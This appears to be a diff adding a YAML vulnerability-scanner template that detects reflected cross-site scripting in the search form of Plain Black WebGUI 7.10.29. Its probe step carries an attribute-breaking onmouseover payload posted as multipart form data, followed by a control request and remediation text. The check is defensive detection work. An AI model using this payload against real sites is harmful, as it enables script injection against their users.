@@ -1,0 +1,117 @@
+# Plain Black WebGUI 7.10.29 — reflected cross-site scripting in the style-underground search form (no CVE)
+#
+# A multipart POST to /style-underground/search prints the keywords field back into an attribute without escaping
+# the quote, so a value that closes the attribute adds an event handler.
+#
+# Detection (QoD 75, category xss): /style-underground/search under /WebGUI, /webgui or the web root must answer
+# HTTP 200 with the ">WebGUI Links<" marker and not echo the request; the form POST with
+# keywords=1" onmouseover=prompt(<random>) bad=" must then answer HTTP 200 with the injected handler returned
+# unescaped. Control: the same POST with a plain keywords value must reflect the marker without the handler.
+#
+# Ported from OpenVAS/Greenbone NVT 2015/gb_webgui_search_xss_vuln.nasl (GPL-2.0-only).
+# Improvement: random marker instead of document.cookie, and a control request.
+uid: c08726e7-7de4-4d1b-9f38-bb905b9abbb7
+name: "WebGUI search cross-site scripting"
+description: |
+  The search form of the style-underground page of Plain Black WebGUI 7.10.29 and earlier writes the keywords field
+  into an HTML attribute without escaping the quote character, so a crafted form post injects an event handler that
+  runs in the browser of the user who submits it.
+
+  The test checks that the WebGUI search page is served, posts the form with keywords that close the attribute and
+  add an onmouseover handler carrying a random marker, and reports the server when the handler is returned
+  unescaped. Nothing is stored on the target.
+cves: []
+severity: medium
+category: xss
+confidence_base: 0.30
+tags: [webgui, plainblack, perl, xss, reflected]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ m: "noctis" + rand_hex(6) }
+    store_as: g
+
+  - id: init-l
+    action: set_var
+    var_name: l
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["/WebGUI", "/webgui", ""]
+
+  - id: init-p
+    action: set_var
+    var_name: p
+    var_value: {status: 0, body: ""}
+
+  - id: init-c
+    action: set_var
+    var_name: c
+    var_value: {status: 0, body: ""}
+
+  - id: landing
+    action: http_request
+    method: GET
+    path: "{{dir}}/style-underground/search?x={{g.m}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: l
+
+  - id: probe
+    action: http_request
+    method: POST
+    path: "{{dir}}/style-underground/search"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    headers:
+      Content-Type: "multipart/form-data; boundary=---------------------------99533922720439277032114782214"
+    body: "-----------------------------99533922720439277032114782214\r\nContent-Disposition: form-data; name=\"doit\"\r\n\r\n1\r\n-----------------------------99533922720439277032114782214\r\nContent-Disposition: form-data; name=\"keywords\"\r\n\r\n1\" onmouseover=prompt({{g.m}}) bad=\"\r\n-----------------------------99533922720439277032114782214--\r\n"
+    condition: 'l.status == 200 && type_of(l.body) == "string" && l.body.contains(">WebGUI Links<") && !l.body.contains(g.m)'
+    store_as: p
+
+  - id: control
+    action: http_request
+    method: POST
+    path: "{{dir}}/style-underground/search"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    headers:
+      Content-Type: "multipart/form-data; boundary=---------------------------99533922720439277032114782214"
+    body: "-----------------------------99533922720439277032114782214\r\nContent-Disposition: form-data; name=\"doit\"\r\n\r\n1\r\n-----------------------------99533922720439277032114782214\r\nContent-Disposition: form-data; name=\"keywords\"\r\n\r\n{{g.m}}\r\n-----------------------------99533922720439277032114782214--\r\n"
+    condition: 'p.status == 200 && type_of(p.body) == "string" && p.body.contains("\" onmouseover=prompt(" + g.m + ") bad=\"")'
+    store_as: c
+
+  - id: verdict
+    action: script
+    code: |
+      let inj = "\" onmouseover=prompt(" + g.m + ") bad=\"";
+      let pb = if type_of(p.body) == "string" { p.body } else { "" };
+      let cb = if type_of(c.body) == "string" { c.body } else { "" };
+      #{ hit: p.status == 200 && pb.contains(inj) && c.status == 200 && !cb.contains(inj) && cb.contains(g.m) }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.hit
+    pattern: "^true$"
+    condition: "res.hit"
+    on_match:
+      finding:
+        title: "WebGUI search cross-site scripting"
+        description: "The search page returned the injected event handler from the keywords field unescaped, while a post with a plain value was reflected as text."
+        remediation: "Update WebGUI to a release that escapes the keywords field of the search form."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{dir}}/style-underground/search reflected the injected event handler carrying the random marker unescaped"
+      stop: true
